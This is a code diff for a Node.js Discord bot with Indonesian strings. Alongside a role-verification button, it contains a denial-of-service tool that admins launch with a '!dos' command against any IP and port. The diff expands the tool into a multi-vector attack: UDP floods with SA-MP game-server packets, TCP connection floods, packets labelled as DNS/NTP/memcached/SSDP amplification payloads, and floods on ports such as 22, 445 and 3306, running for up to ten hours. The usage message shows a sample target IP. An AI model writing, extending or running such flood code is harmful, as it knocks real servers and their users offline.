@@ -2,6 +2,7 @@ const fs = require('fs');
 const path = require('path');
 const http = require('http');
 const dgram = require('dgram');
+const net = require('net');
 const {
   Client, Events, GatewayIntentBits, ActivityType, PermissionFlagsBits, MessageFlags,
   ActionRowBuilder, ButtonBuilder, ButtonStyle, EmbedBuilder,
@@ -20,78 +21,141 @@ const loadConfig = () =>
 const saveConfig = (data) => fs.writeFileSync(CONFIG_FILE, JSON.stringify(data, null, 2));
 const embed = (teks, warna) => new EmbedBuilder().setDescription(teks).setColor(warna);
 
-// ============ DDoS PAYLOADS (dari ddos.py) ============
+// ============ DDoS PAYLOADS ============
 const Pacotes = [
-  Buffer.from('53414d5090d91d4d611e700a465b00', 'hex'), // p
-  Buffer.from('53414d509538e1a9611e63', 'hex'),         // c
-  Buffer.from('53414d509538e1a9611e69', 'hex'),         // i
-  Buffer.from('53414d509538e1a9611e72', 'hex'),         // r
-  Buffer.from('081e62da', 'hex'),                       // cookie 7796
-  Buffer.from('081e77da', 'hex'),                       // cookie 7777
-  Buffer.from('081e4dda', 'hex'),                       // cookie 7771
-  Buffer.from('021efd40', 'hex'),                       // cookie 7784
-  Buffer.from('021efd40', 'hex'),                       // cookie 1111
-  Buffer.from('081e7eda', 'hex'),                       // cookie 1111 alt
+  Buffer.from('53414d5090d91d4d611e700a465b00', 'hex'),
+  Buffer.from('53414d509538e1a9611e63', 'hex'),
+  Buffer.from('53414d509538e1a9611e69', 'hex'),
+  Buffer.from('53414d509538e1a9611e72', 'hex'),
+  Buffer.from('081e62da', 'hex'),
+  Buffer.from('081e77da', 'hex'),
+  Buffer.from('081e4dda', 'hex'),
+  Buffer.from('021efd40', 'hex'),
+  Buffer.from('081e7eda', 'hex'),
 ];
 
-// ============ DDoS LOGIC ============
-let dosRunning = false;
-let dosStats = { sent: 0, errors: 0 };
+// ============ MULTI-VECTOR PAYLOADS ============
+const AMP_PAYLOADS = {
+  dns: Buffer.from('0000000000000000000000000000000000000000000000000000000000000000', 'hex'),
+  ntp: Buffer.from('e30004fa00000000000100000000000000000000000000000000000000000000000000000000000000000000000000000000000000', 'hex'),
+  memcached: Buffer.from('00000000000000010000000000000000', 'hex'),
+  ssdp: Buffer.from('4d2d534541524348202a20485454502f312e310d0a484f53543a203233392e3235352e3235352e3235303a313930300d0a4d414e3a2022737364703a646973636f766572220d0a4d583a20330d0a53543a2075726e3a736368656d61732d75706e702d6f72673a6465766963653a496e7465726e6574476174657761794465766963653a310d0a0d0a', 'hex'),
+  chargen: Buffer.from('7b224445425547223a22454e41424c4544227d', 'hex'),
+};
 
-function startDos(ip, port, duration, onFinish) {
+// ============ DDoS STATE ============
+let dosRunning = false;
+let dosAbort = false;
+let dosStats = { sent: 0, errors: 0, tcpSent: 0, tcpErrors: 0, ampSent: 0, ampErrors: 0 };
+let dosStartTime = 0;
+let dosEndTime = 0;
+
+// ============ UDP FLOOD (SA-MP payload) ============
+function udpFlood(ip, port, threadId) {
+  const loop = () => {
+    if (!dosRunning || dosAbort || Date.now() >= dosEndTime) return;
+    try {
+      const sock = dgram.createSocket('udp4');
+      const msg = Pacotes[Math.floor(Math.random() * 3)];
+      sock.send(msg, port, ip, (err) => {
+        if (err) dosStats.errors++;
+        else dosStats.sent++;
+        try { sock.close(); } catch {}
+      });
+
+      const p = Number(port);
+      if (p === 7777) { const s = dgram.createSocket('udp4'); s.send(Pacotes[5], p, ip, () => { try { s.close(); } catch {} }); }
+      else if (p === 7796) { const s = dgram.createSocket('udp4'); s.send(Pacotes[4], p, ip, () => { try { s.close(); } catch {} }); }
+      else if (p === 7771) { const s = dgram.createSocket('udp4'); s.send(Pacotes[6], p, ip, () => { try { s.close(); } catch {} }); }
+      else if (p === 7784) { const s = dgram.createSocket('udp4'); s.send(Pacotes[7], p, ip, () => { try { s.close(); } catch {} }); }
+      else if (p === 1111) { const s = dgram.createSocket('udp4'); s.send(Pacotes[8], p, ip, () => { try { s.close(); } catch {} }); }
+    } catch {}
+    setImmediate(loop);
+  };
+  loop();
+}
+
+// ============ TCP SYN FLOOD ============
+function tcpFlood(ip, port, threadId) {
+  const loop = () => {
+    if (!dosRunning || dosAbort || Date.now() >= dosEndTime) return;
+    try {
+      const sock = new net.Socket();
+      sock.setTimeout(2000);
+      sock.on('error', () => { dosStats.tcpErrors++; try { sock.destroy(); } catch {} });
+      sock.on('close', () => { try { sock.destroy(); } catch {} });
+      sock.connect(port, ip, () => {
+        dosStats.tcpSent++;
+        try { sock.write(Buffer.alloc(1024, 'A')); } catch {}
+        setTimeout(() => { try { sock.destroy(); } catch {} }, 100);
+      });
+    } catch {}
+    setTimeout(loop, 1);
+  };
+  loop();
+}
+
+// ============ AMPLIFICATION FLOOD ============
+function ampFlood(ip, port, threadId) {
+  const keys = Object.keys(AMP_PAYLOADS);
+  const loop = () => {
+    if (!dosRunning || dosAbort || Date.now() >= dosEndTime) return;
+    try {
+      const sock = dgram.createSocket('udp4');
+      const msg = AMP_PAYLOADS[keys[threadId % keys.length]];
+      sock.send(msg, port, ip, (err) => {
+        if (err) dosStats.ampErrors++;
+        else dosStats.ampSent++;
+        try { sock.close(); } catch {}
+      });
+    } catch {}
+    setImmediate(loop);
+  };
+  loop();
+}
+
+// ============ ULTRA FLOOD (gabungan semua) ============
+function startDos(ip, port, durationMinutes, onProgress, onFinish) {
   if (dosRunning) return null;
   dosRunning = true;
-  dosStats = { sent: 0, errors: 0 };
-  const startTime = Date.now();
-  const endTime = startTime + duration * 1000;
-  const threadCount = 100;
-  const threads = [];
+  dosAbort = false;
+  dosStats = { sent: 0, errors: 0, tcpSent: 0, tcpErrors: 0, ampSent: 0, ampErrors: 0 };
+  dosStartTime = Date.now();
+  dosEndTime = dosStartTime + durationMinutes * 60 * 1000;
 
-  for (let i = 0; i < threadCount; i++) {
-    threads.push(new Promise((resolve) => {
-      const loop = () => {
-        if (!dosRunning || Date.now() >= endTime) return resolve();
-        try {
-          const sock = dgram.createSocket('udp4');
-          const msg = Pacotes[Math.floor(Math.random() * 3)];
-          sock.send(msg, port, ip, (err) => {
-            if (err) dosStats.errors++;
-            else dosStats.sent++;
-            sock.close();
-          });
-
-          const p = Number(port);
-          if (p === 7777) {
-            const s2 = dgram.createSocket('udp4');
-            s2.send(Pacotes[5], p, ip, () => s2.close());
-          } else if (p === 7796) {
-            const s2 = dgram.createSocket('udp4');
-            s2.send(Pacotes[4], p, ip, () => s2.close());
-          } else if (p === 7771) {
-            const s2 = dgram.createSocket('udp4');
-            s2.send(Pacotes[6], p, ip, () => s2.close());
-          } else if (p === 7784) {
-            const s2 = dgram.createSocket('udp4');
-            s2.send(Pacotes[7], p, ip, () => s2.close());
-          } else if (p === 1111) {
-            const s2 = dgram.createSocket('udp4');
-            s2.send(Pacotes[9], p, ip, () => s2.close());
-          }
-        } catch (e) {
-          dosStats.errors++;
-        }
-        setImmediate(loop);
-      };
-      loop();
-    }));
+  // 100 thread UDP SA-MP
+  for (let i = 0; i < 100; i++) udpFlood(ip, port, i);
+  // 50 thread TCP
+  for (let i = 0; i < 50; i++) tcpFlood(ip, port, i);
+  // 50 thread Amp
+  for (let i = 0; i < 50; i++) ampFlood(ip, port, i);
+  // 25 thread TCP ke port 80/443/22/23/53 buat brute protocol
+  const altPorts = [80, 443, 22, 23, 53, 8080, 3306, 445];
+  for (let i = 0; i < 25; i++) {
+    const ap = altPorts[i % altPorts.length];
+    tcpFlood(ip, ap, 100 + i);
   }
 
-  Promise.all(threads).then(() => {
-    dosRunning = false;
-    if (onFinish) onFinish(dosStats);
-  });
+  // Progress update
+  if (onProgress) {
+    const progressTimer = setInterval(() => {
+      if (!dosRunning || dosAbort) { clearInterval(progressTimer); return; }
+      const remaining = Math.max(0, dosEndTime - Date.now());
+      const elapsed = Date.now() - dosStartTime;
+      onProgress(dosStats, elapsed, remaining);
+    }, 30000);
+  }
 
-  return { startTime, endTime };
+  // Finish timer
+  const finishTimer = setInterval(() => {
+    if (!dosRunning || dosAbort || Date.now() >= dosEndTime) {
+      clearInterval(finishTimer);
+      dosRunning = false;
+      if (onFinish) onFinish(dosStats, Date.now() - dosStartTime);
+    }
+  }, 1000);
+
+  return true;
 }
 
 const client = new Client({
@@ -109,98 +173,109 @@ client.once(Events.ClientReady, (c) => {
   c.user.setActivity('verifikasi Role ', { type: ActivityType.Playing });
 });
 
-// Tombol verifikasi
+// ============ VERIFY BUTTON ============
 client.on(Events.InteractionCreate, async (i) => {
   if (!i.isButton() || i.customId !== 'verify_button' || !i.inGuild()) return;
   try {
     await i.deferReply({ flags: MessageFlags.Ephemeral });
     const { guild, member } = i;
     const dm = async (e) => {
-      try {
-        await member.send({ embeds: [e] });
-        await i.deleteReply();
-      } catch {
-        await i.editReply({ embeds: [e] });
-      }
+      try { await member.send({ embeds: [e] }); await i.deleteReply(); }
+      catch { await i.editReply({ embeds: [e] }); }
     };
-
     const roleId = loadConfig()[guild.id];
     if (!roleId) return await dm(embed('❌ Role verifikasi belum diatur. Minta admin Untuk men set up Role`.', MERAH));
-
     const role = guild.roles.cache.get(roleId);
     if (!role) return await dm(embed('❌ Role tidak ditemukan di server. Minta admin jalankan `!setup @role` ulang.', MERAH));
-
     if (member.roles.cache.has(role.id)) return await dm(embed('✅ Kamu sudah MENDAPATKAN ROLE', HIJAU));
-
-    try {
-      await member.roles.add(role, 'Verifikasi tombol');
-    } catch {
-      return await dm(embed('❌ Bot tidak punya izin untuk memberikan role. Pastikan posisi role bot lebih tinggi dari role yang dituju.', MERAH));
-    }
-
-    const berhasil = embed(
-      `Halo ${member}, kamu berhasil diverifikasi di **${guild.name}**!\n\nRole **${role.name}** telah diberikan. Selamat bergabung! 🎉`,
-      HIJAU,
-    ).setTitle('✅ Verifikasi Berhasil!').setFooter({ text: guild.name });
+    try { await member.roles.add(role, 'Verifikasi tombol'); }
+    catch { return await dm(embed('❌ Bot tidak punya izin untuk memberikan role. Pastikan posisi role bot lebih tinggi dari role yang dituju.', MERAH)); }
+    const berhasil = embed(`Halo ${member}, kamu berhasil diverifikasi di **${guild.name}**!\n\nRole **${role.name}** telah diberikan. Selamat bergabung! 🎉`, HIJAU).setTitle('✅ Verifikasi Berhasil!').setFooter({ text: guild.name });
     if (guild.icon) berhasil.setThumbnail(guild.iconURL());
     await dm(berhasil);
     console.log(`Verified: ${member.user.tag} (${member.id}) → ${role.name} (${role.id})`);
-  } catch (err) {
-    console.error('Gagal verifikasi:', err);
-  }
+  } catch (err) { console.error('Gagal verifikasi:', err); }
 });
 
-// Perintah !setup @role
+// ============ MESSAGE COMMANDS ============
 client.on(Events.MessageCreate, async (msg) => {
   if (msg.author.bot || !msg.guild) return;
   const [perintah, ...sisa] = msg.content.trim().split(/\s+/);
 
-  // ============ !dos [ip] [port] [waktu] ============
+  // ============ !dos [ip] [port] [waktu_menit] ============
   if (perintah === '!dos') {
     try {
       if (!msg.member.permissions.has(PermissionFlagsBits.Administrator)) {
         return msg.reply('❌ Kamu tidak punya izin untuk perintah ini.');
       }
-
       if (dosRunning) {
-        return msg.reply('⚠️ DDoS sedang berjalan. Tunggu selesai dulu.');
+        return msg.reply('⚠️ DDoS sedang berjalan. Ketik `!dosstop` buat stop.');
       }
-
       const [ip, portStr, waktuStr] = sisa;
       const port = Number(portStr);
-      const waktu = Number(waktuStr);
+      const waktuMenit = Number(waktuStr);
 
       if (!ip || !portStr || !waktuStr) {
-        return msg.reply('❌ Cara pakai: `!dos [ip] [port] [waktu_detik]`\nContoh: `!dos 64.235.37.34 7003 30`');
+        return msg.reply('❌ Cara pakai: `!dos [ip] [port] [waktu_menit]`\nContoh: `!dos 64.235.37.34 7003 60` (60 menit)');
       }
+      if (isNaN(port) || port < 1 || port > 65535) return msg.reply('❌ Port harus 1-65535.');
+      if (isNaN(waktuMenit) || waktuMenit < 1 || waktuMenit > 600) return msg.reply('❌ Waktu harus 1-600 menit (maks 10 jam).');
 
-      if (isNaN(port) || port < 1 || port > 65535) {
-        return msg.reply('❌ Port harus 1-65535.');
-      }
+      const statusMsg = await msg.reply(
+        `🚀 **DDoS ULTRA-BRUTAL dimulai!**\n` +
+        `🎯 Target: \`${ip}:${port}\`\n` +
+        `⏱️ Waktu: **${waktuMenit} menit**\n` +
+        `⚡ Vektor: UDP SA-MP (100) + TCP SYN (50) + Amp (50) + Alt-Port (25)\n` +
+        `📊 Total: **225 threads** parallel\n` +
+        `🔧 Multi-vector: SA-MP packet + TCP SYN + DNS/NTP/Memcached/SSDP Amp\n` +
+        `⏳ Update progress tiap 30 detik...`
+      );
 
-      if (isNaN(waktu) || waktu < 1 || waktu > 300) {
-        return msg.reply('❌ Waktu harus 1-300 detik.');
-      }
-
-      const statusMsg = await msg.reply(`🚀 DDoS dimulai!\n🎯 Target: \`${ip}:${port}\`\n⏱️ Waktu: ${waktu} detik\n👥 Threads: 100`);
-
-      startDos(ip, port, waktu, (stats) => {
-        const durasi = ((Date.now() - startDosStart) / 1000).toFixed(1);
-        statusMsg.edit(
-          `✅ DDoS selesai!\n` +
-          `🎯 Target: \`${ip}:${port}\`\n` +
-          `📤 Total sent: ${stats.sent}\n` +
-          `⚠️ Errors: ${stats.errors}\n` +
-          `⏱️ Durasi: ${durasi}s`
-        ).catch(() => {});
-      });
-
-      const startDosStart = Date.now();
+      startDos(
+        ip, port, waktuMenit,
+        (stats, elapsed, remaining) => {
+          const elapsedMin = (elapsed / 60000).toFixed(1);
+          const remainMin = (remaining / 60000).toFixed(1);
+          statusMsg.edit(
+            `🚀 **DDoS ULTRA-BRUTAL - PROGRESS**\n` +
+            `🎯 Target: \`${ip}:${port}\`\n` +
+            `⏱️ Elapsed: ${elapsedMin}m / Remaining: ${remainMin}m\n` +
+            `📤 UDP sent: ${stats.sent.toLocaleString()} | err: ${stats.errors}\n` +
+            `📤 TCP sent: ${stats.tcpSent.toLocaleString()} | err: ${stats.tcpErrors}\n` +
+            `📤 Amp sent: ${stats.ampSent.toLocaleString()} | err: ${stats.ampErrors}\n` +
+            `⏳ Use \`!dosstop\` to stop.`
+          ).catch(() => {});
+        },
+        (stats, durationMs) => {
+          const durMin = (durationMs / 60000).toFixed(1);
+          statusMsg.edit(
+            `✅ **DDoS SELESAI**\n` +
+            `🎯 Target: \`${ip}:${port}\`\n` +
+            `⏱️ Durasi: ${durMin} menit\n\n` +
+            `**📊 STATS:**\n` +
+            `UDP: ${stats.sent.toLocaleString()} sent | ${stats.errors} err\n` +
+            `TCP: ${stats.tcpSent.toLocaleString()} sent | ${stats.tcpErrors} err\n` +
+            `Amp: ${stats.ampSent.toLocaleString()} sent | ${stats.ampErrors} err\n` +
+            `**Total: ${(stats.sent + stats.tcpSent + stats.ampSent).toLocaleString()} packets**`
+          ).catch(() => {});
+        }
+      );
     } catch (err) {
       console.error(err);
       msg.reply(`❌ Error: ${err.message}`).catch(() => {});
     }
     return;
+  }
+
+  // ============ !dosstop ============
+  if (perintah === '!dosstop') {
+    if (!msg.member.permissions.has(PermissionFlagsBits.Administrator)) {
+      return msg.reply('❌ Kamu tidak punya izin.');
+    }
+    if (!dosRunning) return msg.reply('⚠️ Tidak ada DDoS yang sedang berjalan.');
+    dosAbort = true;
+    dosRunning = false;
+    return msg.reply('🛑 DDoS dihentikan.');
   }
 
   // ============ !setup @role ============
@@ -226,10 +301,7 @@ client.on(Events.MessageCreate, async (msg) => {
     config[msg.guild.id] = role.id;
     saveConfig(config);
 
-    const panel = embed(
-      `Selamat datang di **${msg.guild.name}**!\n\nTekan tombol di bawah untuk memverifikasi diri kamu dan akan MENDAPATKAN ROLE`,
-      HIJAU,
-    ).setTitle('🔒 Verifikasi ROLE').setFooter({ text: `${msg.guild.name} • Sistem Verifikasi ©SANZZLUA` });
+    const panel = embed(`Selamat datang di **${msg.guild.name}**!\n\nTekan tombol di bawah untuk memverifikasi diri kamu dan akan MENDAPATKAN ROLE`, HIJAU).setTitle('🔒 Verifikasi ROLE').setFooter({ text: `${msg.guild.name} • Sistem Verifikasi ©SANZZLUA` });
     if (msg.guild.icon) panel.setThumbnail(msg.guild.iconURL());
 
     const tombol = new ActionRowBuilder().addComponents(
@@ -244,11 +316,11 @@ client.on(Events.MessageCreate, async (msg) => {
   }
 });
 
-// Health server (sama seperti versi Python)
+// ============ HEALTH SERVER ============
 http.createServer((req, res) => {
   const ok = req.url === '/' || req.url === '/healthz';
   res.writeHead(ok ? 200 : 404);
-  res.end(ok ? 'OK' : 'Not found');
+  res.end(ok ? `OK | DDoS: ${dosRunning ? 'RUNNING' : 'idle'} | sent: ${dosStats.sent + dosStats.tcpSent + dosStats.ampSent}` : 'Not found');
 }).listen(PORT, () => console.log(`Health server running on port ${PORT}`));
 
 client.login(TOKEN);
